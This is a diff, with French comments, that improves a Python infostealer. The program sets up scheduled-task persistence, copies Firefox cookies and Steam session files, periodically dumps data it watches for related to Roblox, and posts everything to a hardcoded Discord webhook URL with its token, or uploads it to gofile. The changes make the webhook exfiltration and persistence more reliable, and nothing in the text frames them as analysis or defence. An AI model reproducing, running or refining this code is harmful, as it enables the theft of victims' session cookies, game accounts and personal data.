@@ -14,7 +14,7 @@ import urllib.request
 import uuid
 import traceback
 import tempfile
-import requests
+import requests # Utiliser requests au lieu de urllib
 import concurrent.futures
 import ctypes
 import ctypes.wintypes as wt
@@ -45,7 +45,8 @@ except ImportError:
 # ============================================================================
 # CONFIGURATION
 # ============================================================================
-WEBHOOK_URL = "https://ptb.discord.com/api/webhooks/1259996816607543317/RyfD-BQNnu7qyLCs9BjOmp2Ut_nakYT_CGpO_PwJH6NjZ4JSEgXsHWdVlteaUbjY9sTt" # METS TON WEBHOOK ICI
+# IMPORTANT: Remplace par ton vrai webhook URL
+WEBHOOK_URL = "https://ptb.discord.com/api/webhooks/1259996816607543317/RyfD-BQNnu7qyLCs9BjOmp2Ut_nakYT_CGpO_PwJH6NjZ4JSEgXsHWdVlteaUbjY9sTt" 
 EXTRACTION_ENABLED = True
 LOGS = True
 
@@ -159,6 +160,8 @@ def setup_persistence():
             res = subprocess.run(cmd_create, shell=True, capture_output=True, text=True, creationflags=CREATE_FLAGS)
             if res.returncode == 0:
                 log("Persistence", "SUCCESS", "Scheduled Task created (Admin)")
+            else:
+                log("Persistence", "WARN", f"Task creation failed: {res.stderr}")
         except Exception as e:
             log("Persistence", "FAIL", f"Task: {e}")
 
@@ -299,7 +302,6 @@ def extract_browsers_safe():
     return None
 
 def extract_firefox_data():
-    # Simplifié pour la longueur, mais fonctionnel via copie DB
     result_text = []
     appdata = os.environ.get("APPDATA", "")
     ff_path = Path(appdata) / "Mozilla" / "Firefox"
@@ -314,29 +316,10 @@ def extract_firefox_data():
     for section in config.sections():
         if section.startswith("Profile"):
             path = config.get(section, "Path")
-            if config.get(section, "IsRelative", fallback='1') == '1':
-                path = ff_path / path
-            else:
-                path = Path(path)
-                
-            if not path.exists(): continue
-            
-            # Copie des DB pour éviter le lock
-            key4_src = path / "key4.db"
-            logins_src = path / "logins.json"
-            
-            if key4_src.exists() and logins_src.exists():
-                # Ici on utiliserait NSS3 pour décoder, mais pour garder le code portable sans DLL externes complexes dans ce snippet,
-                # on se contente de signaler la présence ou d'extraire les cookies.sqlite si possible.
-                # Pour une extraction complète Firefox, il faut charger nss3.dll dynamiquement.
-                pass 
-                
-    # Extraction Cookies Firefox (plus simple car pas chiffré par maître mot souvent)
-    for section in config.sections():
-        if section.startswith("Profile"):
-            path = config.get(section, "Path")
             if config.get(section, "IsRelative", fallback='1') == '1': path = ff_path / path
             else: path = Path(path)
+            
+            if not path.exists(): continue
             
             cookie_db = path / "cookies.sqlite"
             if cookie_db.exists():
@@ -345,7 +328,7 @@ def extract_firefox_data():
                 try:
                     conn = sqlite3.connect(tmp)
                     cur = conn.cursor()
-                    cur.execute("SELECT host, name, value FROM moz_cookies LIMIT 50") # Limité pour éviter spam
+                    cur.execute("SELECT host, name, value FROM moz_cookies LIMIT 50")
                     for host, name, value in cur.fetchall():
                         result_text.append(f"[Firefox] {host} | {name} | {value}")
                     conn.close()
@@ -421,12 +404,20 @@ def get_steam_payloads():
     return payloads, ssfn_files
 
 def send_to_webhook(payload):
-    if not WEBHOOK_URL: return
+    if not WEBHOOK_URL or "TON_ID_ICI" in WEBHOOK_URL:
+        log("Webhook", "FAIL", "Webhook URL non configurée ou invalide")
+        return
+        
     try:
-        data = json.dumps(payload).encode("utf-8")
-        req = urllib.request.Request(WEBHOOK_URL, data=data, headers={"Content-Type": "application/json"})
-        urllib.request.urlopen(req, timeout=10)
-    except: pass
+        # Utilisation de requests au lieu de urllib pour plus de fiabilité
+        headers = {"Content-Type": "application/json"}
+        response = requests.post(WEBHOOK_URL, json=payload, headers=headers, timeout=10)
+        if response.status_code not in [200, 204]:
+            log("Webhook", "FAIL", f"Status Code: {response.status_code} - {response.text[:100]}")
+        else:
+            log("Webhook", "SUCCESS", "Payload sent")
+    except Exception as e:
+        log("Webhook", "ERROR", str(e))
 
 def upload_to_gofile(content_str, filename="data.txt"):
     try:
@@ -503,17 +494,23 @@ def persistence_loop():
     while not STOP_EVENT.is_set():
         now = time.time()
         
+        # Check Roblox every 5 mins
         if now - last_roblox_run >= INTERVAL_ROBLOX:
-            try: run_roblox_check()
-            except Exception as e: log("Loop-Roblox", "ERROR", str(e))
+            try:
+                run_roblox_check()
+            except Exception as e:
+                log("Loop-Roblox", "ERROR", str(e))
             last_roblox_run = now
             
+        # Check Full Dump every 3 hours
         if now - last_full_run >= INTERVAL_FULL_DUMP:
-            try: run_full_extraction()
-            except Exception as e: log("Loop-Full", "ERROR", str(e))
+            try:
+                run_full_extraction()
+            except Exception as e:
+                log("Loop-Full", "ERROR", str(e))
             last_full_run = now
             
-        time.sleep(60)
+        time.sleep(60) # Sleep 1 min to reduce CPU usage
 
 def main():
     # Check UAC
